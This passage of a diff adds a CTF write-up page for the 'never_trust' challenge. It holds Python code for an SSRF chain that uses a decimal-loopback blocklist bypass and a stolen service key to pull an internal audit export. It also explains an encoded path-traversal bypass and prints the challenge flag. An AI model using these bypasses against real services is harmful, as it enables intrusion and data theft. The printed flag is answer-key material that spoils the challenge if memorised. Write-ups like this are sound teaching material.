+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">    url = <span class="hljs-string">f&quot;http://<span class="hljs-subst">{LOOPBACK_DEC}</span>:<span class="hljs-subst">{INTPORT}</span><span class="hljs-subst">{path}</span>&quot;</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">    url += (<span class="hljs-string">&quot;?&quot;</span> + query) <span class="hljs-keyword">if</span> query <span class="hljs-keyword">else</span> <span class="hljs-string">&quot;?&quot;</span>   <span class="hljs-comment"># push the forced suffix into the query</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">    _, body = http_get(gateway + <span class="hljs-string">&quot;/api/query&quot;</span>, {<span class="hljs-string">&quot;X-Amazhip-Url&quot;</span>: url, <span class="hljs-string">&quot;X-Amazhip-Token&quot;</span>: token})</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">    <span class="hljs-keyword">return</span> json.loads(body)</span></span></code></pre>
+      
+    </figure><p><strong>Get the ticket, redeem it.</strong> The export call carries the stolen key as a Bearer token and
+returns a download URL containing a one-time ticket; I pull the ticket out and call the
+download path, ending the query with <code>&amp;</code> so the gateway&#39;s forced suffix becomes a
+valueless parameter instead of eating the ticket value:</p>
+<figure class="wu-code" data-lines="6">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-9" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-9"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">r = ssrf(gateway, <span class="hljs-string">f&quot;<span class="hljs-subst">{admin_prefix}</span>/audit/export&quot;</span>, token=service_key)</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">ticket = re.search(<span class="hljs-string">r&quot;/audit/download\?ticket=([0-9a-fA-F]+)&quot;</span>, r[<span class="hljs-string">&quot;upstream_body&quot;</span>]).group(<span class="hljs-number">1</span>)</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">r = ssrf(gateway, <span class="hljs-string">f&quot;<span class="hljs-subst">{admin_prefix}</span>/audit/download&quot;</span>,</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">         query=<span class="hljs-string">f&quot;ticket=<span class="hljs-subst">{ticket}</span>&amp;&quot;</span>, token=service_key)</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">flag = re.search(<span class="hljs-string">r&quot;bi0sctf\{[^}]+\}&quot;</span>, r[<span class="hljs-string">&quot;upstream_body&quot;</span>], re.I).group(<span class="hljs-number">0</span>)</span></span></code></pre>
+      
+    </figure><p>The download comes back as <code>{&quot;export&quot;: &quot;audit-2026-11&quot;, &quot;flag&quot;: &quot;bi0sCTF{...}&quot;}</code>.</p>
+<h2 id="flags"><a class="wu-anchor" href="#flags" aria-hidden="true">#</a>Flag(s)</h2>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-10" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-10"><code class="language-text">bi0sCTF{…}</code></pre>
+      
+    </figure><p>The value inside the braces is a base64-looking blob rather than a phrase, which fits an
+&quot;audit export&quot; that carries a signed object; I did not need to interpret it, only read it
+out of the JSON <code>flag</code> field.</p>
+<h2 id="notes-pitfalls"><a class="wu-anchor" href="#notes-pitfalls" aria-hidden="true">#</a>Notes / Pitfalls</h2>
+<ul>
+<li><strong><code>../</code> is rejected; <code>%2e%2e%2f</code> is not.</strong> The guard scans the raw query, so the plain
+spelling gets a <code>400 bad asset name</code> and an encoded one sails through. This is the whole
+bug, and it looks like a working check right up until you encode the dots.</li>
+<li><strong><code>127.0.0.1</code> and <code>localhost</code> are both blocked; <code>2130706433</code> is not.</strong> The blocklist is
+plain substring matching with no decimal-IP normalisation, so the alternative spelling of
+the same address walks straight past it.</li>
+<li><strong>The forced <code>/rest/api/2/myself</code> suffix is the first thing that bit me.</strong> My first SSRF
+attempt sent a bare <code>/ops/v2/&lt;prefix&gt;/audit/export</code> and got a 404 from the internal
+service, because the gateway had requested <code>.../audit/export/rest/api/2/myself</code>. You have
+to terminate the supplied URL with <code>?</code> so the suffix is demoted to a query string.</li>
+<li><strong>The ticket parameter needs the trailing <code>&amp;</code>.</strong> <code>internal.py</code> reads <code>ticket</code> with
+<code>parse_qs</code>. Without the <code>&amp;</code>, the last parameter on the wire is
+<code>ticket=&lt;t&gt;/rest/api/2/myself</code> and the value is wrong; with it, the forced suffix becomes
+its own valueless parameter and <code>ticket</code> is exactly the hex string.</li>
+<li>The download ticket is one-time (<code>_tickets.discard(ticket)</code>), so a second call with the
+same ticket returns <code>403 invalid or used ticket</code> — read the export once.</li>
+</ul>
+<h2 id="artifacts-in-this-folder"><a class="wu-anchor" href="#artifacts-in-this-folder" aria-hidden="true">#</a>Artifacts in this folder</h2>
+<table>
+<thead>
+<tr>
+<th>Path</th>
+<th>What</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>work/exploit.py</code></td>
+<td>Full chain: traversal read, port discovery, SSRF export/download</td>
+</tr>
+<tr>
+<td><code>work/never_trust/challenge/app.py</code></td>
+<td>Public gateway (both bugs)</td>
+</tr>
+<tr>
+<td><code>work/never_trust/challenge/internal.py</code></td>
+<td>Internal flag service (audit export/download)</td>
+</tr>
+<tr>
+<td><code>work/never_trust/challenge/start.sh</code></td>
+<td>Writes <code>runtime/ops.json</code>; pipes flag on stdin</td>
+</tr>
+<tr>
+<td><code>work/never_trust/challenge/themes/amazhip.json</code></td>
+<td>Names the <code>X-Amazhip-*</code> headers</td>
+</tr>
+<tr>
+<td><code>challenge.json</code></td>
+<td>Platform metadata</td>
+</tr>
+<tr>
+<td><code>never_trust.zip</code></td>
+<td>Original handout</td>
+</tr>
+</tbody></table>
+
+      </div>
+
+      <section class="flagbox" id="flag-sec" aria-labelledby="flag-h">
+        <h2 class="sech" id="flag-h">Flag</h2>
+        <p class="muted small">Hidden until you ask for it, so reading the writeup does not spoil the answer.</p>
+        <div class="flagrow">
+          <button class="btn btn-primary" type="button" id="reveal">Reveal flag</button>
+          <code class="flagval" id="flagval" hidden>bi0sCTF{S88DHAdCzIVG0uX3xz4ULg==}</code>
+          <button class="btn btn-ghost" type="button" id="copy" hidden>Copy flag</button>
+        </div>
+        <details class="flag-fallback"><summary>Show the flag</summary><code class="flagval">bi0sCTF{S88DHAdCzIVG0uX3xz4ULg==}</code></details>
+      </section>
+
+      <section class="related" aria-labelledby="rel-h">
+          <h2 class="sech" id="rel-h">Related writeups</h2>
+          <div class="frame"><ul class="wlist">
+            <li><a href="hold-your-horses.html"><span class="wt">Hold Your Horses</span><span class="ws">TOCTOU on a withheld request body</span><span class="wb">An axum middleware checks the race timer against the request head; withhold the bet body, let the race run, then send it to bet on a horse you can already see winning.</span><span class="wm">Web, platypwnies 2026</span></a></li>
+            <li><a href="behind-the-curtain.html"><span class="wt">Behind the Curtain</span><span class="ws">three flag pieces in public, unauthenticated files</span><span class="wb">Three pieces of a flag sit in an HTML comment, a linked CSS file, and a page robots.txt tells crawlers to avoid - none of them actually protected.</span><span class="wm">Web, L3m0n CTF 2026</span></a></li>
+            <li><a href="git-leak.html"><span class="wt">Git Leak</span><span class="ws">stale remote branch still holds the old signing key</span><span class="wb">A portal that serves its own .git directory has a squashed-looking clean history, but an unmerged remote branch still carries the JWT signing key the squash was supposed to hide.</span><span class="wm">Web, L3m0n CTF 2026</span></a></li>
+          </ul></div>
+        </section>
+      <nav class="pn" aria-label="More from bi0sCTF 2026">
+          <a href="../events/bi0sctf-2026.html"><span>Event</span><b>bi0sCTF 2026</b></a>
+          <a href="ironvault.html"><span>Next</span><b>ironvault</b></a>
+        </nav>
+    </article>
+
+    <aside class="rail" aria-label="Writeup tools">
+      <div class="rail-box spoil-box">
+        <fieldset class="spoil">
+          <legend>How much to show</legend>
+          <div class="seg">
+            <label><input type="radio" name="lvl" value="none">None</label>
+            <label><input type="radio" name="lvl" value="hints" checked>Hints</label>
+            <label><input type="radio" name="lvl" value="all">Everything</label>
+          </div>
+          <p class="meta" id="lvlHelp" aria-live="polite"></p>
+        </fieldset>
+      </div>
+      <nav class="rail-box tocbox" aria-labelledby="toc-h">
+        <h2 id="toc-h">On this page</h2>
+        <ul class="toc">
+            <li><a href="#tldr">TL;DR</a></li>
+            <li><a href="#summary">Summary</a></li>
+            <li><a href="#recon">Recon</a></li>
+            <li><a href="#the-vulnerability">The vulnerability</a></li>
+            <li><a href="#the-exploit">The exploit</a></li>
+            <li><a href="#flags">Flag(s)</a></li>
+            <li><a href="#notes-pitfalls">Notes / Pitfalls</a></li>
+            <li><a href="#artifacts-in-this-folder">Artifacts in this folder</a></li>
+            <li><a href="#flag-sec">Flag</a></li>
+          </ul>
+      </nav>
+    </aside>
+  </div>
+  </div>
+</main>
+
+<footer class="foot">
+  <div class="wrap">
+    <div>
+      <a href="../index.html" class="foot-brand"><img src="../images/brand/logo-96.webp" alt="" width="28" height="28" />NxT_CTFs</a>
+      <p>A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="foot-links">
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+    <div class="foot-bottom">
+      <span>&copy; 2026 NxT_CTFs. Break things. Capture flags.</span>
+      
+    </div>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=e6b95de2" defer></script>
+<script src="../js/writeup.js?v=6e543b59" defer></script>
+</body>
+</html>
